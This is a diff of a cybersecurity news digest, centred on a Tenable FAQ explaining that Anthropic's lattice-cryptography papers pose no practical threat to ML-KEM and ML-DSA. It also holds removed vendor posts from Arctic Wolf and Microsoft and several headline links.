-In practice, agility means changing algorithms through configuration or a routine update, not a multi-year rewrite. If research like this is ever improved into a practical attack, agile organizations change a setting and move on. Others start an emergency migration.
-
-Agility depends on a few things you can check: knowing where each algorithm is used, running supported software whose crypto libraries can be updated, setting algorithms through central policy rather than hard-coding them, and preferring services that can negotiate several algorithms rather than one.
-
-How can I tell how agile my environment is?
-
-Tenable shows you where you stand on the things that make agility possible:
-
-Where each algorithm runs. The Cryptographic Inventory view in Tenable One, built from the Cryptographic Inventory scan template and plugin 277652, lists the algorithms each TLS and SSH service offers. Tenable One Cloud Exposure does the same for HTTPS endpoints in your cloud environments.
-
-Whether services can negotiate more than one option. Plugins 277654 and 70657 show every key exchange group a server supports. A service that offers a hybrid group alongside classical ones is configured for change. A service locked to a single option, common on appliances and embedded devices, is a warning sign.
-
-Whether your crypto libraries can take an update. Plugin 168007 (OpenSSL Installed (Linux)) reports every OpenSSL copy on a host with its version, and whether the operating system manages it or it is bundled inside an application.
-
-Whether algorithms are set by central policy. Compliance audits check settings such as the RHEL system-wide crypto policy (including its post-quantum option), OpenSSH key exchange configuration, and Windows FIPS and TLS cipher-suite policy.
-
-Where change will be hard. Plugins 121007 and 121008 find known hard-coded private keys, which usually mean firmware you can't reconfigure.
-
-What Tenable doesn't measure directly is how long a change would take you. A practical gauge: when guidance changes, such as enabling hybrid key exchange, track how quickly your post-quantum dashboards move.
-
-How should I evaluate claims like this one?
-
-Listen to cryptographers, not rumors. In the days before publication, social media claimed that RSA had been broken. It hadn't. The useful signal came from the papers themselves and from independent cryptographers who reviewed them before release and explained what they did and did not mean.
-
-When the next claim appears:
-
-Wait for the primary source. A paper, a standards body, or a named group of cryptographers, not a screenshot or a rumor.
-
-Look for independent expert review. Groups such as the Cryptography Incident Review Group, NIST, and national agencies such as CISA, the UK's NCSC, and Germany's BSI publish assessments you can rely on.
-
-Separate asymptotic results from practical attacks. "Faster in theory" is not "broken in practice." Ask whether anyone has shown an attack at the key sizes actually deployed.
-
-Change parameters and algorithms when the standards bodies say so. Not when a headline does.
-
-What should I do now?
-
-Don't overreact. No deployed system needs an emergency change because of this research.
-
-Build for crypto agility. Know where each algorithm runs, keep crypto libraries supported and updatable, and set algorithms through policy and configuration, not code.
-
-Keep moving key exchange off RSA and elliptic curves. Services with no post-quantum key exchange are the ones exposed to harvest now, decrypt later. Prefer hybrid key exchange, such as X25519MLKEM768, which keeps classical protection in place alongside ML-KEM.
-
-Use the highest security level your applications can support, as the review group recommends.
-
-Follow the cryptography community. Watch NIST and the review group's statements, and change parameters when they advise it.
-
-How can Tenable help?
-
-No new plugins are needed for this research. Tenable's existing post-quantum coverage helps with the steps above, starting with finding which services already use post-quantum key exchange and which don't.
-
-Get more information
-
-Anthropic's announcement
-
-The four papers and their Lean 4 formalization
-
-Cryptography Incident Review Group: "Initial Assessment of Anthropic's Findings on Lattice Cryptography"
-
-NIST CSWP 39: Considerations for Achieving Crypto Agility: Strategies and Practices
-
-NIST FIPS 203: Module-Lattice-Based Key-Encapsulation Mechanism Standard
-
-NIST FIPS 204: Module-Lattice-Based Digital Signature Standard
-
-Michele Mosca, "Cybersecurity in an era with quantum computers: will we be ready?"
-
-Why a cryptographic inventory is key for addressing the quantum computing threat
-
-Join Tenable's Research Special Operations (RSO) Team on Tenable Connect for further discussion of the latest cyber threats.
-
-Learn more about Tenable One, the exposure management platform for the modern attack surface.
 
 ### [Canada Spots AI Threats to Government Networks](https://www.darkreading.com/cyber-risk/canada-ai-threats-government-networks)
 2026-12-01 · Dark Reading
@@ -21576,6 +22602,157 @@ Nick Kakolowski, senior director, CISO research at IANS, commented: “Like othe
 
 He added: “Taking on new responsibilities, particularly around AI, can create opportunities for larger increases. The link is modest, and company size still matters more, but AI ownership is one of the few pay factors a CISO can influence directly.”
 
+### [Anthropic's lattice cryptography papers: Frequently asked questions about what they mean for post-quantum security](https://www.tenable.com/blog/anthropics-lattice-cryptography-papers-what-they-mean-for-post-quantum-security)
+2026-12-01 · Tenable Cyber Exposure Alerts · Anthropic
+
+> The new quantum algorithm is "galactic": faster than known attacks only for key sizes far larger than any in use
+
+Anthropic has published four theoretical papers on lattice cryptography, the math behind the new post-quantum standards ML-KEM and ML-DSA. The headline result is real, but it has no practical effect on today's security. Here's what was found, what it doesn't mean, and what to keep doing.
+
+Key takeaways
+
+There is no practical impact. The new quantum algorithm is "galactic": faster than known attacks only for key sizes far larger than any in use. For ML-KEM and ML-DSA as deployed, it is dramatically slower than existing attacks.
+
+Keep migrating to post-quantum cryptography. The real, unchanged risk is that a future quantum computer breaks RSA and elliptic-curve cryptography. ML-KEM and ML-DSA remain among the strongest options available.
+
+Make crypto agility the priority. Anthropic and the independent cryptographers who reviewed the work agree: use hybrid setups, and design systems so any one algorithm can be replaced quickly. Knowing where each algorithm runs is the first step, and Tenable can show you that today.
+
+Background
+
+On November 30, 2026, Anthropic announced and published four papers on lattice-based cryptography, a branch of post-quantum cryptography, with a verifiable code representation of their results. Anthropic says the results were found using unreleased Claude models, and that it shared them in draft with a group of outside cryptographers and the US government before release. That group, the Cryptography Incident Review Group, received the results on November 16 and published an initial assessment the same day as the papers.
+
+The results had been rumored for days, including false claims that RSA had been broken. Cryptographer Nadim Kobeissi had confirmed a significant result existed and that it did not concern RSA, and an alleged paper title circulated. The published title of the main paper is "Galactic quasi-polynomial quantum algorithms for integral and module lattices."
+
+Frequently asked questions
+
+What did Anthropic find?
+
+Anthropic found a new quantum algorithm for attacking lattice cryptography, including the math problem behind ML-KEM and ML-DSA. In theory, it's faster than the best previously known attacks. In practice, it gets faster only once keys are far larger than any in real use.
+
+The paper says so itself: "The algorithms are galactic: the bounds on their running times are asymptotic, and the algorithms are not practical for the parameter sets of ML-KEM and ML-DSA." In one example from the paper, a single step of the algorithm on a lattice of rank 1,024 prepares about 2^840 copies of a quantum state. For comparison, the observable universe has roughly 2^266 atoms.
+
+At the key sizes actually in use, the new attack is slower than the existing ones, and those existing attacks are already far beyond practical reach.
+
+There's another reason the speedup misses the real standards. ML-KEM and ML-DSA build their lattices from blocks of a fixed size (256). To get stronger, they stack more of those blocks rather than making each block bigger. The new algorithm's advantage grows as the blocks get bigger, so it doesn't gain on the standards as they're designed.
+
+Anthropic also published three more papers, which prove new connections between different lattice problems. Anthropic says these make it more confident in the security of "unstructured" lattices, a simpler kind of lattice that schemes such as FrodoKEM use.
+
+What are post-quantum cryptography (PQC), lattice-based cryptography, and Lean formalization?
+
+Post-quantum cryptography (PQC) deals with cryptographic algorithms thought to be resistant to quantum computing. Lattice-based cryptography is a form of PQC which uses enormous multi-dimensional grids of dots (lattices) instead of prime-number math used by traditional cryptography. Lean is a programming language used for writing mathematical proofs that can be checked by a computer. It is currently favored by AI for mathematics research.
+
+Which algorithms does the research cover?
+
+The research studies ML-KEM and ML-DSA, the main new post-quantum standards, and finds no practical impact on either. It doesn't affect algorithms built on other kinds of math, and it doesn't change the real risk: a future quantum computer breaking RSA and elliptic-curve cryptography.
+
+What is ML-KEM, and why was this news?
+
+ML-KEM (FIPS 203) is the NIST standard for agreeing on a secret key in a way designed to resist quantum computers. Its signature counterpart is ML-DSA (FIPS 204). Both get their security from lattices: grids of points in hundreds of dimensions, where recovering a key means finding a nearby grid point through added noise. To keep keys small and fast, both build their lattices from structured polynomials, and that structure is what the new paper studies.
+
+ML-KEM is already the default post-quantum key exchange in major browsers, content delivery networks and OpenSSH, usually as a hybrid such as X25519MLKEM768. Any credible attack on it would matter, which is why the rumors drew so much attention.
+
+Is my data at risk?
+
+Not from this research. Anthropic states that "the results do not have practical, real-world consequences for today's security systems," and that it tested whether the algorithm could be extended into a practical threat to widely deployed schemes. It could not. The review group, which estimated the attack's cost with AI help, writes that against ML-KEM and ML-DSA the new algorithm "requires vastly more computation than the best previously known attacks. Those earlier attacks are already far beyond practical reach, and the scale of the new attack is galactic." Even 2^1,000 quantum operations, it adds, "would be far below its cost for the smallest parameter sets (ML-KEM-512 and ML-DSA-44), even under assumptions favorable to the attacker."
+
+"the results do not have practical, real-world consequences for today's security systems,"
+
+The risk that does exist today is the one that drove post-quantum migration in the first place. A large quantum computer running Shor's algorithm will break RSA, Diffie-Hellman, and elliptic-curve cryptography. Attackers can record encrypted traffic now and decrypt it later. Cryptographer Michele Mosca put the timing as an inequality: if the time your data must stay secret plus the time your migration takes exceeds the time until such a computer exists, you are already behind. That calculation is unchanged by this paper.
+
+Does this change what I should do about ML-KEM?
+
+No. Anthropic says it still believes ML-KEM and ML-DSA "are two of the strongest public key algorithms available," and there is no need to change parameters or remove them.
+
+It does add a long-term consideration. Anthropic describes the results as lowering its "long-term confidence in structured lattices" and as "a limited signal that weaknesses in structured lattices could be found in the future." The review group adds an honest caveat: "It is reasonable to expect that the attack will be improved in the near future. A key question is whether such improvements will actually reduce the cost of breaking the NIST standards or other practical structured-lattice systems."
+
+That is why both Anthropic and the review group recommend the same hedges. The review group's recommendations are to:
+
+continue the transition, because "delaying the transition would prolong reliance on existing systems that can be broken with far fewer quantum resources than this new attack requires"
+
+"choose the highest security level each application can support"
+
+use "hybrids that combine schemes based on different mathematical foundations"
+
+design "agile systems so that individual schemes can be replaced quickly if the need arises"
+
+It also asks NIST and other standards bodies to prioritize additional public-key systems "based on diverse designs, even at some cost in efficiency."
+
+Why is crypto agility the main recommendation?
+
+Because no one can promise that any single algorithm will hold forever. NIST defines crypto agility as "the capabilities needed to replace and adapt cryptographic algorithms in protocols, applications, software, hardware, firmware, and infrastructures while preserving security and ongoing operations." Its guidance on crypto agility anticipates exactly this kind of news: "In the worst case, a breakthrough cryptanalytic technique can indicate the need for an immediate algorithm transition. Crypto agility is needed to smoothly implement such a transition."
+
+In practice, agility means changing algorithms through configuration or a routine update, not a multi-year rewrite. If research like this is ever improved into a practical attack, agile organizations change a setting and move on. Others start an emergency migration.
+
+Agility depends on a few things you can check: knowing where each algorithm is used, running supported software whose crypto libraries can be updated, setting algorithms through central policy rather than hard-coding them, and preferring services that can negotiate several algorithms rather than one.
+
+How can I tell how agile my environment is?
+
+Tenable shows you where you stand on the things that make agility possible:
+
+Where each algorithm runs. The Cryptographic Inventory view in Tenable One, built from the Cryptographic Inventory scan template and plugin 277652, lists the algorithms each TLS and SSH service offers. Tenable One Cloud Exposure does the same for HTTPS endpoints in your cloud environments.
+
+Whether services can negotiate more than one option. Plugins 277654 and 70657 show every key exchange group a server supports. A service that offers a hybrid group alongside classical ones is configured for change. A service locked to a single option, common on appliances and embedded devices, is a warning sign.
+
+Whether your crypto libraries can take an update. Plugin 168007 (OpenSSL Installed (Linux)) reports every OpenSSL copy on a host with its version, and whether the operating system manages it or it is bundled inside an application.
+
+Whether algorithms are set by central policy. Compliance audits check settings such as the RHEL system-wide crypto policy (including its post-quantum option), OpenSSH key exchange configuration, and Windows FIPS and TLS cipher-suite policy.
+
+Where change will be hard. Plugins 121007 and 121008 find known hard-coded private keys, which usually mean firmware you can't reconfigure.
+
+What Tenable doesn't measure directly is how long a change would take you. A practical gauge: when guidance changes, such as enabling hybrid key exchange, track how quickly your post-quantum dashboards move.
+
+How should I evaluate claims like this one?
+
+Listen to cryptographers, not rumors. In the days before publication, social media claimed that RSA had been broken. It hadn't. The useful signal came from the papers themselves and from independent cryptographers who reviewed them before release and explained what they did and did not mean.
+
+When the next claim appears:
+
+Wait for the primary source. A paper, a standards body, or a named group of cryptographers, not a screenshot or a rumor.
+
+Look for independent expert review. Groups such as the Cryptography Incident Review Group, NIST, and national agencies such as CISA, the UK's NCSC, and Germany's BSI publish assessments you can rely on.
+
+Separate asymptotic results from practical attacks. "Faster in theory" is not "broken in practice." Ask whether anyone has shown an attack at the key sizes actually deployed.
+
+Change parameters and algorithms when the standards bodies say so. Not when a headline does.
+
+What should I do now?
+
+Don't overreact. No deployed system needs an emergency change because of this research.
+
+Build for crypto agility. Know where each algorithm runs, keep crypto libraries supported and updatable, and set algorithms through policy and configuration, not code.
+
+Keep moving key exchange off RSA and elliptic curves. Services with no post-quantum key exchange are the ones exposed to harvest now, decrypt later. Prefer hybrid key exchange, such as X25519MLKEM768, which keeps classical protection in place alongside ML-KEM.
+
+Use the highest security level your applications can support, as the review group recommends.
+
+Follow the cryptography community. Watch NIST and the review group's statements, and change parameters when they advise it.
+
+How can Tenable help?
+
+No new plugins are needed for this research. Tenable's existing post-quantum coverage helps with the steps above, starting with finding which services already use post-quantum key exchange and which don't.
+
+Get more information
+
+Anthropic's announcement
+
+The four papers and their Lean 4 formalization
+
+Cryptography Incident Review Group: "Initial Assessment of Anthropic's Findings on Lattice Cryptography"
+
+NIST CSWP 39: Considerations for Achieving Crypto Agility: Strategies and Practices
+
+NIST FIPS 203: Module-Lattice-Based Key-Encapsulation Mechanism Standard
+
+NIST FIPS 204: Module-Lattice-Based Digital Signature Standard
+
+Michele Mosca, "Cybersecurity in an era with quantum computers: will we be ready?"
+
+Why a cryptographic inventory is key for addressing the quantum computing threat
+
+Join Tenable's Research Special Operations (RSO) Team on Tenable Connect for further discussion of the latest cyber threats.
+
+Learn more about Tenable One, the exposure management platform for the modern attack surface.
+
 ### [Anthropic Opens Claude Mythos 5.2 to Vetted Government Cyber Teams in AWS GovCloud](https://news.google.com/rss/articles/CBMihAFBVV95cUxPVk1hVEpSUXl1dk02eFU1bTNhWjJQb25vejFZblk2alByLWxicWs4TE83elZxODIwSmpoZktsVENFNUh2V0FFRG5Sa0hMOG96YXdpVWlyWTFiSXNkaGNrdHlEYlNvNlUzMWl6N0NtREM0WFl5RERERmhuMjdqRVczRGZtUkk?oc=5)
 2026-12-01 · Google News: Booz Allen Hamilton · Anthropic
 
@@ -21621,137 +22798,6 @@ Speaking about Veracode’s involvement in the coalition, the firm's founder, Ch
 “The industry has spent twenty years finding vulnerabilities after they exist. With Nemotron, we can help developers prevent vulnerabilities earlier in development – putting decades of application security data behind open models, so the code agents produce is secure by default, for enterprises and for the US government,” he added.
 
 Image credits: Mamun_Sheikh / Justlight / Shutterstock.com
-
-### [Meet the New Arctic Wolf Portal, Built for the AI Era](https://arcticwolf.com/resources/blog/meet-the-new-arctic-wolf-portal-built-for-the-ai-era/)
-2026-12-01 · Arctic Wolf Blog · Arctic Wolf
-
-> Expanded Identity Threat Detection and Response (ITDR) Integrations Identity remains a primary attack path
-
-It’s never been harder to be a security practitioner. Organizations are being flooded with what feels like a tsunami of AI headlines and new risks while being asked to support their own organization’s safe use of AI. They must simultaneously protect their organization from AI, while also helping their organization leverage AI.
-
-The new Arctic Wolf® Portal helps them do both. It’s launching today, and it’s built to be fast and trustworthy. Alongside many usability and experience improvements, it introduces two marquee features we think customers will love. One helps you trust the AI working on your behalf. The other shows you the AI your employees already use.
-
-SwarmView gives Aurora MDR customers full transparency into the Aurora Agentic SOC so you can verify its work. Pick an investigation and see which AI agents weighed in and what each one concluded. You’ll also see how confident each agent was and when a human expert stepped in.
-
-Shadow AI Discovery (available in beta for Aurora MDR customers) finds the AI tools already in use across your organization. It builds that inventory from telemetry we already collect, so there’s nothing new to deploy. We rate each tool by the data exposure it creates and flag the ones you don’t manage.
-
-Beyond those two features, the whole portal has changed. We rebuilt it from the ground up for the AI era, so security teams have one place to access their Arctic Wolf solutions, see findings alongside investigations, and get fast answers to their questions.
-
-It all starts with a new home page that shows what needs attention at a glance. Findings and alerts sit in one connected view with risk insights and investigation details. Response actions and security data live there too. Teams spend less time jumping between tools and more time acting on what matters.
-
-The new home page of the Arctic Wolf Portal makes it even easier for customers to understand findings, explore investigations, and stay informed about their security posture.
-
-The home page is where most customers will start, but it’s only one part of the new Arctic Wolf Portal. We also added new ways to understand how the Aurora Agentic SOC works, see where AI is in use, and get answers quickly without digging through mountains of data. Here’s a closer look at some of the major new features.
-
-SwarmView™
-
-As more of the work inside the Aurora Agentic SOC runs through AI, customers want to understand how decisions are made. SwarmView gives Aurora Managed Detection and Response (MDR) customers a view into the Aurora Agentic SOC and the Swarm of Experts behind every decision. Customers can see which agents weighed in on an investigation, what each concluded, and how confident each was. They can also see when a human security expert stepped in to guide a decision, along with any agents that were skipped or failed and the reason why.
-
-With SwarmView, customers can validate what led to a finding and check the work for themselves. That gives security leaders a clear record they can stand behind and builds confidence in the decisions the Aurora Agentic SOC makes on their behalf.
-
-SwarmView shows which agents weighed in on an investigation, what each concluded, and when a human expert stepped in.
-
-Shadow AI Discovery™ (Beta)
-
-Employees are adopting AI tools faster than security teams can track them. Most organizations already have a position on AI use, but few can say which AI services are in use or what data is flowing into them. Each new AI tool, integration, and service also expands the attack surface that attackers can target.
-
-Shadow AI Discovery, now in beta for Aurora MDR customers, builds an inventory of the AI tools in use across an organization from telemetry we already collect, so customers don’t need to deploy new agents or sensors. It detects AI service activity across network, identity, and endpoint telemetry and rates each service by the data exposure it creates. Each service is labeled as managed or unknown, giving teams a clear checklist to review.
-
-Customers can run the Shadow AI Discovery report ad hoc, or on a schedule they set. Results and guidance can also be delivered by their Concierge Security Team through a Security In-Depth Posture Review (SPiDR) to help customers turn findings into policy. Over time, each report helps teams track adoption trends and confirm whether their AI policies are holding.
-
-Shadow AI Discovery labels each AI service as sanctioned or unknown and rates the data exposure it creates.
-
-Response Actions From the Investigation View
-
-Reviewing a finding and acting on it often happen in different places. Every switch between tools adds time while an attacker may still have access.
-
-Customers can now review recommended response actions and run approved ones directly from the investigation in the Arctic Wolf Portal. Each option, such as closing a user session, disabling an account, or resetting a password, is shown with its context and whether it can be reversed. Every action is recorded alongside investigation activity, so teams keep a clear audit trail.
-
-Review recommended response actions and run approved ones without leaving the investigation.
-
-Investigation Performance Metrics
-
-Knowing a finding was resolved is useful. Knowing how long it took, and where the time went, is what helps teams improve.
-
-The Your Agentic SOC view in the Arctic Wolf Portal shows Mean Time to Trusted Action (MTTA) and Mean Time to Resolve (MTTR), so customers can see how findings move from detection through resolution. It also tracks time to first customer response, and shows investigation and response activity over time. Together, these metrics give teams a clear measure of investigation outcomes and the effectiveness of their security operations.
-
-The Your Agentic SOC view tracks time to trusted action, customer response, and resolution.
-
-Natural Language Search in Data Explorer
-
-Answering security questions takes time when it requires knowing exactly where data lives and how to query it.
-
-Data Explorer now supports natural language search, translating plain-language questions into the right search criteria. Users can also build queries visually or write advanced queries with Aurora Query Language, which supports filtering, sorting, advanced operators, and regular expressions. New field guidance highlights the relevant fields for each log source, and AI-generated summaries and visualizations surface notable activity and trends in search results.
-
-These updates make security data accessible to users at every skill level of security expertise, so teams can spend less time searching and more time investigating what matters.
-
-Ask questions in plain language and get AI-generated summaries of what the data shows.
-
-New Aurora Security Assistant Skills
-
-Customers often move between separate dashboards, reports, and reviews to understand their environment, which takes time away from reducing risk.
-
-Aurora Security Assistant added seven new skills that give security teams fast, self-guided answers to more of their security operations questions. The new skills cover Security Journey guidance, Security Posture In-Depth Review (SPiDR) guidance, threat intelligence enrichment, critical vulnerabilities, patch status, asset risk, and conversation history.
-
-Customers can now ask a question in plain language and get the answer they need, such as why a patch failed or which assets still need to be scanned. Conversation history means they can also pick up a discussion where they left off.
-
-Aurora Security Assistant answers questions about patch status, asset risk, and more in plain language.
-
-Role-Based Access Control
-
-As more people across an organization use the Arctic Wolf Portal, admins need a simple way to control who can see and do what.
-
-Single tenant role-based access control lets admins create user groups, assign roles to users or groups, and build custom roles. A read-only audit log shows who changed access and when, and admins can ask Aurora Security Assistant who holds a role or why a user can’t see a feature.
-
-More Enhancements Across the Portfolio
-
-In addition to the launch of the new Arctic Wolf Portal, we’ve added a number of new features and capabilities across our portfolio this month. These updates help teams stay on top of their security from anywhere, approve response actions faster, and stop endpoint and identity attacks earlier in the attack chain.
-
-Aurora Adaptive Threat Protection
-
-Attackers increasingly use valid credentials, native admin tools, and AI-driven automation to blend in with normal activity. Some malware now calls out to large language models while it runs, so part of the attack never sits on disk where traditional tools look for it. Traditional endpoint tools were built to stop threats after they occur, which leaves a gap when an attack doesn’t look malicious until it’s too late. Ransomware remains a clear example, appearing in 44% of Aurora Incident Response cases.
-
-Recent incident data shows how quickly this is accelerating. October 2026 was the busiest month on record for our Aurora Incident Response team. Among organizations that weren’t Arctic Wolf customers, ransomware cases rose 77% and network intrusion incidents rose 96% compared with an average month.
-
-Aurora Adaptive Threat Protection is a new endpoint security solution that uses AI-powered, intent-based detection to identify and disrupt ransomware, credential theft, and other attacks earlier in the attack chain. It tracks the full history of endpoint activity, so it can recognize an attack that would otherwise look like a series of unrelated, legitimate actions.
-
-When it identifies malicious activity, Smart Rollback reverses the full attack chain and returns systems to their state before the attacker established persistence. Because it runs alongside a customer’s existing endpoint protection platform (EPP) and endpoint detection and response (EDR) tools, teams can add protection without replacing the tools they already rely on.
-
-This helps teams stop attacks sooner, return to normal operations faster, and spend less time on response and remediation. Aurora Adaptive Threat Protection is now generally available for Windows.
-
-The Attack Map shows the full chain of an attack once Aurora Adaptive Threat Protection identifies it.
-
-Arctic Wolf Mobile App
-
-Security work happens everywhere, and teams need key information and workflows when they’re away from their desks.
-
-The Arctic Wolf Mobile App is now available in English, French, and Japanese, giving global teams a consistent experience across regions. Users can take patch actions, check Cloud Scanner and Sensor information, and run Data Nexus lookups from a case. An all-new “More” tab brings Threat Bulletins, Reports, and Briefings together in one place.
-
-Aurora Vulnerability Management customers with the Resolve add-on can now take patch action on the go with the Arctic Wolf Mobile App.
-
-Active Response and Containment Approvals in Slack (Beta)
-
-The response actions now built into the Arctic Wolf Portal also reach teams where they already work.
-
-Containment Approvals in Slack, now in beta, sends containment requests from the Swarm of Experts to a direct Slack message. Teams can approve supported actions without waiting on a phone call, and every approval is recorded in the case audit trail.
-
-Teams can review and approve supported containment actions directly in Slack.
-
-Expanded Identity Threat Detection and Response (ITDR) Integrations
-
-Identity remains a primary attack path. Attackers don’t always break in. Sometimes they sign in with a hijacked session or misuse an administrator account, and their activity looks like a real employee’s. Many teams receive identity alerts but can’t watch them around the clock or connect them to activity elsewhere in their environment.
-
-Identity Threat Detection and Response (ITDR) is a capability of Aurora MDR that works with the identity tools customers already own. We ingest telemetry and detections from identity providers, privileged access management tools, and identity protection tools, including Okta, Microsoft Entra ID, Cisco Duo, PingOne, and JumpCloud. We then correlate that identity activity with endpoint, network, cloud, email, and application activity.
-
-The Aurora Agentic SOC investigates 24×7 with humans in the loop. With the customer’s permission, Active Response can disable accounts, end sessions, force password resets, and manage group membership on supported platforms. This quarter, we also added new Active Response actions for Idira (formerly CyberArk), including closing a user session and adding or removing a user from a role.
-
-Want to Go Deeper?
-
-To see how these updates work together in practice, watch the replay of our November What’s New, What’s Next webinar. It highlights several of these innovations and shows how security teams can apply them in their day-to-day operations.
-
-To stay informed of upcoming releases and updates, please subscribe to our newsletter through our online Resource Center. Customers can also stay informed via Arctic Circle, Arctic Wolf’s Customer Community, while partners have access to the Arctic Wolf Partner Portal.
-
-If you have questions about a specific product or service, or want to learn more, request a demo and we’ll walk you through it.
 
 ### [Canada Detects Suspected AI-Enabled Intrusions in Government Networks](https://www.infosecurity-magazine.com/news/canada-government-ai-enabled/)
 2026-12-01 · Infosecurity Magazine
@@ -22273,8 +23319,11 @@ If this means that fewer quantum computing resources are required for a successf
 
 In any case, CISOs should focus on lower hanging fruit: the attack vectors that AI-powered threats are already taking advantage of, he added.
 
-### [UNCW Cybersecurity Conference Highlights Emerging Threats and Maritime Cyber Resilience](https://news.google.com/rss/articles/CBMi4gFBVV95cUxOaW9tUTFlM0V3aXM1bzJQNjI2cFJ5aWJfc3JHdG16MV9jYV9OSy1DTmFGQ1pNWnZ6YXMwejN4T2VuUUdhU29hMnR3MnFKWl9iSXRFU1BTR29mSXhqcEdhTkNjTVByOFZZRm1NZFZOS2ZHUUVYc3Y4N1NWR3pld0hhYWFZSXd0c19MdjByQ21hTkkwU2VPS2FEVzVBa2xKODlLbHppdWVOZjBMVUlsMDl1aEVUMXBqdUlJOFJpNHNLaDZ3YV9RRG0ySnFpZFY1emxldlVWY2dudjRmd1FqaTJLMVBB?oc=5)
+### [AI is taking jobs, but creating them in the cybersecurity field](https://news.google.com/rss/articles/CBMinwFBVV95cUxNZlh1dUoxcUxKV0VFNkIxcS1ja1dNLWF5U0RzajV1aHV4ZnFXa0tJaGVfaVdtZl9Zck9uWmtKS29ZbGFGdzVaWENKTUlLLUtBRElrZjJKN3IzSlR1RENwaGtFdVdwWE1lRHVjajhvSzh5X0g3cWxXM0VZbFZDU1laNzFxaDl6cUlkMDBSVnZFWGk4dFpLUm1LY1ZJZk5sa3c?oc=5)
 2026-12-01 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+
+### [Key enterprise AI trends from the latest EY US AI Pulse Survey](https://news.google.com/rss/articles/CBMiWEFVX3lxTFBkZHphVkUtalVqOXotVjZUZld0bGpOX0piMWhGQ3NUU0hTTDNwaWk0bGJCRFN3dVphanZOdVp5T28zWXRMZkVjZzZBUUI3TGVHWmpPTm50a24?oc=5)
+2026-12-01 · Google News: EY · EY
 
 ### [183: S1REN](https://darknetdiaries.com/episode/183/)
 2026-12-01 · Darknet Diaries
@@ -22970,9 +24019,6 @@ See it live at AWS re:Invent booth #1385, or request a demo.
 ### [In order to ensure that corporate money is properly managed, a fund check that was only conducted at..](https://news.google.com/rss/articles/CBMiT0FVX3lxTFBfc05rbnRHdXkwWTJROURZU0p5b0pBRDRDOUxkLU9rV19Fa1JSX0RkNzE5V19IMmtEbWhiaExZMGIteTJnbzJGN28tLXRWRjg?oc=5)
 2026-11-30 · Google News: PwC · PwC
 
-### [In order to ensure that corporate money is properly managed, a fund check that was only conducted at..](https://news.google.com/rss/articles/CBMiUkFVX3lxTFBiZ2Z1Njc0VEpCQXphZ3lQa0xHRzVJRHVzNlJ0dnc2aC1CTTdrMlM5RDEtQ0UwUnNDQm9sZUZyTFNycnZOTXJVYnhuNG5QRjlfZGc?oc=5)
-2026-11-30 · Google News: PwC · PwC
-
 ### [An Actual End-to-End Encrypted AI Chatbot Has Arrived—Sort Of](https://www.wired.com/story/bel-zero-end-to-end-encrypted-llm-research-preview/)
 2026-11-30 · Wired Security · Secureworks
 
@@ -22988,6 +24034,9 @@ It's also not, in its current form, a very intelligent LLM. The sophistication o
 
 ### [Optiv Consulting (Formerly Part of Optiv Security) Is Now Vobis ARC - A Business Focused On the Intersection of AI Advisory, Risk & Governance, and Cybersecurity](https://news.google.com/rss/articles/CBMiogFBVV95cUxPWTdLZVZRSG5wYnluakRJSVJUamtKSjFoY0xjLUtLdl80R1NlbmNRbFZfQ2VJUU1UR3lIU1JReFBLWXg2QnhsZFk1TU5TbDlWcFhJY0x2OGJSdVhJaENiejNhaTByYUV5VnJsQ1FYS1A1c2o3NnZMZUlGbW1fTkZFZFRZQ1Q3cG91c3htd1NwNUs0QzdyajBOZE5oRjg2WXh6V3c?oc=5)
 2026-11-30 · Google News: Optiv · Optiv
+
+### [Top 12 Cybersecurity Trends to Watch in 2027](https://news.google.com/rss/articles/CBMibEFVX3lxTE0zX2Q1bWpUMkNRT3pwVUh5eC0waGZvTUVOclFOMHpHNl94dHRBekRESDhTX1BueDczRnk5LXVvZWNGbDZ1UjN2a0J4SkRwQmpsOGFqWXV3bVVUSjhGanhEYkFvV3dvYkx2N1hfRw?oc=5)
+2026-11-30 · Google News: PwC · PwC
 
 ### [Netomi unlocks the agentic web for the enterprise](https://openai.com/business/customer-stories/netomi-2026)
 2026-11-30 · OpenAI Blog
@@ -23047,83 +24096,6 @@ Subscribe
 Brought to you by Knocknoc
 
 Knocknoc removes the attack surface of your assets.
-
-### [Defending against ARTEX with Microsoft Perception](https://www.microsoft.com/en-us/security/blog/2026/11/29/defending-against-artex-with-microsoft-perception/)
-2026-11-29 · Microsoft Security Blog · Microsoft Security
-
-> The Threat Intelligence Agent goes first, analyzing the article to identify the threat actors, indicators, vulnerabilities, malware, tactics, and techniques behind the attack
-
-In this article
-
-Protect against a threat playbook
-
-Two articles, one playbook
-
-Try it
-
-In a matter of weeks, ARTEX went from an open-source GitHub project to a working attack tool. Built for autonomous AI penetration testing, the framework can plan and execute an attack loop with little human intervention: a planner agent chooses the next move, worker agents run tools like nmap, curl and Impacket, and the operation continues at machine speed. That rapid evolution has caught the attention of Microsoft Threat Intelligence. Our October report on Storm-0940 examined the actor’s use of ARTEX, and our in-product Microsoft Defender Threat Intelligence report is tracking its abuse by cybercriminals targeting the financial sector.
-
-Microsoft Perception is a multi-agent system that drives security outcomes, and it puts that intelligence to work. Through playbooks, Perception brings agents together to carry out security workflows. With the Protect against a threat playbook, you can pick the Defender article from the drop-down, and four Perception agents work the threat end to end. Threat Intelligence breaks down the article, then Recon checks whether you’re exposed, Detection Authoring builds the detections, and Posture Prioritization ranks what to fix first. With ARTEX the attacker moves at machine speed, and having a single action that goes from threat intelligence to detections and fixes, and can rerun on every new report, is hugely valuable.
-
-Microsoft threat intelligence is built in with Perception, but it isn’t the only intelligence you can use. As threats like ARTEX evolve, Perception can also act on third-party sources. For this post, we ran the same playbook against two sources: our in-product Microsoft Defender Activity Profile covering ARTEX abuse targeting the financial sector and a Wiz Research article covering ARTEX activity targeting IT and software vendors.
-
-A good threat article tells you what the attacker does. It can’t tell you whether you’re exposed or what to fix first and closing that gap is usually days of analyst work. With only the article as input, we evaluated how far Perception could take the analysis, from understanding the threat to identifying exposure and recommended actions.
-
-Everything ran in Microsoft’s internal simulation environment, built to reflect a typical enterprise setup. Because it is simulated, the findings below do not represent a real production deployment.
-
-Protect against a threat playbook
-
